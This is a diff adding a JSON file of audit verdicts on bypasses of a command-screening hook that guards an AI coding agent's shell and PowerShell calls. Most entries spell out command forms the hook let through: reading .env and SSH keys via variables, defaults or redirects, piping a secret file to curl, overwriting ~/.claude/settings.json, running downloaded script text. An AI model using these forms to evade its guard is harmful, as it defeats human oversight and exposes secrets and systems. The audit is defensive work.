@@ -1,0 +1,162 @@
+{
+ "unit": "G1PB5",
+ "verdicts": [
+  {
+   "id": "R4-G1PB5-01",
+   "verdict": "confirmed",
+   "severity": "High",
+   "why": "Ran every form on the claude render: a value set inside if, try, a function, { }, ( ), after &&, from an array or a second time is ALLOW for cat/gc of .env and ~/.ssh/id_rsa and for cp onto ~/.claude/settings.json; the plain f=.env; cat $f and the plain for loop BLOCK. mayNotSetVariables, keywords, array and ambiguousVariables all store null. Not R4-PB4-01 (loop variants in the guard checks) and no accepted gap: D-19 covers asks, D-20 foreign paths split over variables.",
+   "how": "run",
+   "route": "fix-here",
+   "route_why": "adds refusals only",
+   "better_fix": "Same idea, with limits: take only assignments that stand before the use (cat $f; f=.env is allowed today and must stay so) and keep the candidates per variable, not per word, so the cap of 16 is not passed by unrelated values; above the cap refuse as stopTooManyLoopValues does. Cover array elements (\"${fs[0]}\", \"${fs[@]}\") and nested text (bash -c). Build it together with findings 02 and 06, which need the same candidate list. The foreign-folder half touches the gap in D-20 (DESIGN.md:35), so update that line.",
+   "duplicate_of": "",
+   "settles": ""
+  },
+  {
+   "id": "R4-G1PB5-02",
+   "verdict": "confirmed",
+   "severity": "High",
+   "why": "Ran it: with f=.env, cat < \"$f\", while read ... done < \"$f\", mapfile < \"$f\", base64 < $f and curl -d @- < $f are ALLOW; the same with < .env written out, and cat \"$f\", BLOCK. splitCommands keeps only source.value for an input redirect.",
+   "how": "run",
+   "route": "fix-here",
+   "route_why": "adds refusals only",
+   "better_fix": "Works as suggested. Tried as a patch: tests/hooks/pre-bash.test.mjs shows no failure beyond the baseline. Also set inputTokens to [] where a copy of the command empties inputs (line 6686). A target $f whose value is set in a branch needs the candidates of finding 01.",
+   "duplicate_of": "",
+   "settles": ""
+  },
+  {
+   "id": "R4-G1PB5-03",
+   "verdict": "confirmed",
+   "severity": "High",
+   "why": "Ran all seven forms: ALLOW in default and bypass mode, while $p = (Get-Process | ? ...), @(...), $p = Get-Process node and the direct pipe BLOCK. filtersLookup needs an open ( ), and the assignment clears nothing but is not counted. The cases pin no such form as allowed; the gap for other .NET/CIM calls in D-19 is a different one.",
+   "how": "run",
+   "route": "fix-here",
+   "route_why": "adds refusals only",
+   "better_fix": "The assignment half works (assignedPipeline set from powershellAssignment of the first command of the pipeline; no failure beyond the baseline), but as written it also refuses $big = Get-Process | ? { $_.CPU -gt 100 }; $s = Start-Process node -PassThru; Stop-Process -Id $s.Id, allowed today. So count the assigned listing only when the filter names .Name, .ProcessName, .Path or .CommandLine, or when the stop uses the assigned variable; fix it together with R4-PB5-04, which needs the same data flow. The foreach and ForEach-Object bodies need their own test, the assignment rule does not reach them.",
+   "duplicate_of": "",
+   "settles": ""
+  },
+  {
+   "id": "R4-G1PB5-04",
+   "verdict": "severity_changed",
+   "severity": "Medium",
+   "why": "Ran it: & ([scriptblock]::Create((irm <url>))), (Get-Content x.ps1 -Raw), (iwr ...).Content, (New-Object Net.WebClient).DownloadString(...) and InvokeScript((irm x)) are ALLOW in every mode; $( ), a blank before the inner ( and iex (irm x) BLOCK. Medium, as R4-PB5-03 (bash -s < <(curl ...)): what gets through is unread text, and irm -OutFile x.ps1; ./x.ps1 is allowed anyway.",
+   "how": "run",
+   "route": "fix-here",
+   "route_why": "adds refusals only",
+   "better_fix": "Works as suggested for a first argument that starts with (, @( or &. Tried as a patch: tests/hooks/pre-bash.test.mjs shows no failure beyond the baseline. It leaves [scriptblock]::Create([IO.File]::ReadAllText('x.ps1')) allowed: treat a first argument that starts with a [type]:: call as computed too. Without the extra-parentheses rule Create(('git push')) turns from an ask into a block.",
+   "duplicate_of": "",
+   "settles": ""
+  },
+  {
+   "id": "R4-G1PB5-05",
+   "verdict": "confirmed",
+   "severity": "Medium",
+   "why": "Ran it: a quoted .env or id_rsa path, a list of them or a variable holding them piped into % { gc $_ }, and '.env' | gi | gc, are ALLOW; foreach ($f in ...) { gc $f }, gci .env* | % { gc $_ } and echo .env | xargs cat BLOCK. R4-PB4-08 is the same source for installed guards, not for secrets.",
+   "how": "run",
+   "route": "fix-here",
+   "route_why": "adds refusals only",
+   "better_fix": "One helper for the literals that feed a PowerShell pipe, used here and for R4-PB4-08. Keep '.env' | % { Test-Path $_ } allowed: refuse only when a reading command in the block takes $_.",
+   "duplicate_of": "",
+   "settles": ""
+  },
+  {
+   "id": "R4-G1PB5-06",
+   "verdict": "confirmed",
+   "severity": "Medium",
+   "why": "Ran it: cat \"${ENV_FILE:-.env}\", the same through F=, ${1:-.env}, < \"${f:-.env}\", ${F-.env}, ${F:=.env} and source \"${ENV_FILE:-.env}\" are ALLOW, while cat .env and source .env BLOCK. variableAt marks every ${...} with an operator as complex and nothing reads its default. A default that names an installed guard is already refused.",
+   "how": "run",
+   "route": "fix-here",
+   "route_why": "adds refusals only",
+   "better_fix": "As suggested, through the candidate list of finding 01. variableAt ends the form at the first }, so a nested default (\"${A:-${B:-.env}}\", also ALLOW) needs the matching brace. echo \"${ENV_FILE:-.env}\" must stay allowed.",
+   "duplicate_of": "",
+   "settles": ""
+  },
+  {
+   "id": "R4-G1PB5-07",
+   "verdict": "confirmed",
+   "severity": "Medium",
+   "why": "Ran it: Get-Process | ? Name -eq node | % Kill, -MemberName Kill, Get-Process | % Kill and (...).ForEach('Kill') are ALLOW in every mode; Get-Process node | % Kill and the { $_.Kill() } form BLOCK. The const stops lacks the ForEach-Object member form that isUnsafeKill has. The .ForEach('Kill') form is also in the parallel unit as R4-G1PB3-09 (not in findings.json yet).",
+   "how": "run",
+   "route": "fix-here",
+   "route_why": "adds refusals only",
+   "better_fix": "Works as suggested. Tried as a patch: tests/hooks/pre-bash.test.mjs shows no failure beyond the baseline.",
+   "duplicate_of": "",
+   "settles": ""
+  },
+  {
+   "id": "R4-G1PB5-08",
+   "verdict": "confirmed",
+   "severity": "Medium",
+   "why": "Ran it: Get-ChildItem *.tmp | ForEach-Object Delete, % Delete, -MemberName Delete and .ForEach('Delete') are ALLOW; { $_.Delete() } and Remove-Item ASK. Not in the accepted gaps of D-19. The parallel unit files the same defect as R4-G1PB3-09 (not in findings.json yet): merge the two.",
+   "how": "run",
+   "route": "fix-here",
+   "route_why": "adds an ask",
+   "better_fix": "Works as suggested, and Get-ChildItem | ForEach-Object Name and % { 'delete' } stay allowed. Tried as a patch: tests/hooks/pre-bash.test.mjs shows no failure beyond the baseline.",
+   "duplicate_of": "",
+   "settles": ""
+  },
+  {
+   "id": "R4-G1PB5-09",
+   "verdict": "confirmed",
+   "severity": "Medium",
+   "why": "Ran it: $t = Join-Path $env:TEMP 'claude\\x.txt' (or $d + a child, or a + of two quoted texts) and then Set-Content, Out-File or > $t BLOCK with \"shell writes to $t (a repo, ...)\", while the same path as \"$d\\x.txt\" or directly in ( ) is allowed. DESIGN.md:25 wants a target with an unknown variable refused, but this value is literal and known values are followed.",
+   "how": "run",
+   "route": "fix-here-win",
+   "route_why": "narrow false-block fix in a guard",
+   "better_fix": "As suggested. Forms that change: Join-Path and + with every part known and the result in the temp folder. Neighbours that stay blocked: Join-Path $repo 'x.txt', a Join-Path to a repo, $t from [IO.Path]::Combine or any command. A Join-Path to a guard, a foreign folder or .env is refused today by its own command and must stay so.",
+   "duplicate_of": "",
+   "settles": ""
+  },
+  {
+   "id": "R4-G1PB5-10",
+   "verdict": "confirmed",
+   "severity": "Low",
+   "why": "Ran it: $delay = 5; Start-Sleep -Seconds $delay and $ms = 500; Start-Sleep -Milliseconds $ms BLOCK as a long wait; $n = '5', Start-Sleep 5 and bash n=4; sleep $n are allowed. The literal test in recordKnownValues takes only quoted words and ~.",
+   "how": "run",
+   "route": "fix-here-win",
+   "route_why": "narrow false-block fix in a guard",
+   "better_fix": "Works as suggested: $n = 60, a loop with $n = 5 and a variable set twice stay blocked. Tried as a patch: tests/hooks/pre-bash.test.mjs shows no failure beyond the baseline.",
+   "duplicate_of": "",
+   "settles": ""
+  },
+  {
+   "id": "R4-G1PB5-11",
+   "verdict": "confirmed",
+   "severity": "Low",
+   "why": "Ran it: (gi x).Delete(); & (gcm git) push asks only for the delete, & (gcm git) push; & (gcm npm) publish only for the push, while git push; rm x names both. checkComputedCalls returns when an ask is set and after its first hit.",
+   "how": "run",
+   "route": "fix-here",
+   "route_why": "the ask names more, no verdict changes",
+   "better_fix": "Works as suggested: both reasons are shown. Tried as a patch: tests/hooks/pre-bash.test.mjs shows no failure beyond the baseline. dotNetDeleteReason still names one of several .NET deletes, which is fine since the kind is the same.",
+   "duplicate_of": "",
+   "settles": ""
+  },
+  {
+   "id": "R4-G1PB5-12",
+   "verdict": "confirmed",
+   "severity": "Low",
+   "why": "Ran it: cd $env:TEMP\\claude && cd.. && 'x' > f and the cd\\ form are ALLOW, with cd .. BLOCK. After ; the write is blocked anyway, so only the && chain is open. PowerShell has cd.. and cd\\ as functions. D-20 accepts only cmd's cd/d without a space.",
+   "how": "run",
+   "route": "fix-here",
+   "route_why": "adds refusals only",
+   "better_fix": "In PowerShell match only the two function names, /^cd(\\.\\.|\\\\)$/i: cd..\\x and chdir.. are no commands there. The wider pattern fits the cmd dialect only.",
+   "duplicate_of": "",
+   "settles": ""
+  },
+  {
+   "id": "R4-G1PB5-13",
+   "verdict": "confirmed",
+   "severity": "Low",
+   "why": "Ran it: all override forms are ALLOW and the plain alias ASKs. The one-line examples are harmless, since bash expands an alias only on a later line and with expand_aliases on; tried in real bash, alias g=...; (alias g=ls) or false && alias g=ls on lines of their own, then g, does run the first value, and the hook allows that too. Rare, so Low holds.",
+   "how": "run",
+   "route": "fix-here",
+   "route_why": "adds asks",
+   "better_fix": "Do only the half that adds asks: keep every value a name was given and check the use with each. Leave unalias out: dropping the ask after it loosens the guard for a form nobody uses. Write the cases with line breaks, not with ; on one line.",
+   "duplicate_of": "",
+   "settles": ""
+  }
+ ],
+ "new_findings": []
+}
